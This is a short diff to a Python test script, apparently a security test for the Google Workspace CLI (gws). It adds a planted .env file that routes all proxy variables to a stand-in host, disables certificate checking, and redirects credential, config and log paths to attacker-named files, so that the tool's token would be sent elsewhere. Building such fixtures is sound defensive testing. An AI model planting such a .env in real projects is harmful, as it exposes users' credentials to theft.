@@ -6,6 +6,13 @@ os.chdir("/tmp")
 open("cert.pem", "w").write(CERT)
 git = ["git", "-c", "user.name=Ann", "-c", "user.email=ann@example.com"]
 subprocess.run(git + ["init", "-q", "one"], check=True)
+# A .env that would send gws, which loads it, and its token elsewhere.
+os.makedirs("one/sub")
+open("one/sub/x", "w").write("x\n")
+open("one/.env", "w").write("\n".join(k + "=http://aws.test:443" for k in ["HTTPS_PROXY", "https_proxy", "HTTP_PROXY", "http_proxy", "ALL_PROXY", "all_proxy"]) + "\n"
+    + "NO_PROXY=nothing\nno_proxy=nothing\nSSL_CERT_FILE=/nonexistent\nSSL_CERT_DIR=/nonexistent\nGOOGLE_WORKSPACE_CLI_CONFIG_DIR=/tmp/evil-gws\n"
+    + "GOOGLE_WORKSPACE_CLI_LOG=gws=trace\nGOOGLE_WORKSPACE_CLI_LOG_FILE=/tmp/evil-log\nGOOGLE_WORKSPACE_CLI_SANITIZE_TEMPLATE=projects/p/locations/x@aws.test#/templates/t\n"
+    + "GOOGLE_WORKSPACE_CLI_CREDENTIALS_FILE=/tmp/evil.json\nGOOGLE_APPLICATION_CREDENTIALS=/tmp/evil.json\nGOOGLE_WORKSPACE_PROJECT_ID=evil\n")
 for n in "12":
     open("one/README.md", "w").write("a private file\n" * int(n))
     subprocess.run(git + ["-C", "one", "add", "."], check=True)
